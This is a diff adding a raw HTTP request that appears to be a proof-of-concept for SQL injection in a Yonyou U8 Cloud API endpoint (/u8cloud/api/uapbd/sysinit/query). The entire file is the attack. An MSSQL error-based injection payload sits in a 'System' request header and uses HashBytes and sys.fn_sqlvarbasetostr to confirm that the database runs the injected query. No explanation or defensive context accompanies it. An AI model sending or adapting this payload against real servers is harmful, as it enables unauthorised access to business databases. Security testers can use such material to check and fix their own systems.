@@ -1,0 +1,10 @@
+POST /u8cloud/api/uapbd/sysinit/query HTTP/1.1
+Host: 
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+Connection: close
+Content-Length: 2
+Accept-Encoding: gzip
+Content-Type: application/json
+System: test' AND 9219 IN (SELECT (CHAR(113)+(SELECT (CASE WHEN (9219=9219) THEN sys.fn_sqlvarbasetostr(HashBytes('MD5','123456')) ELSE CHAR(48) END))+CHAR(113)))-- ASpL
+
+{}
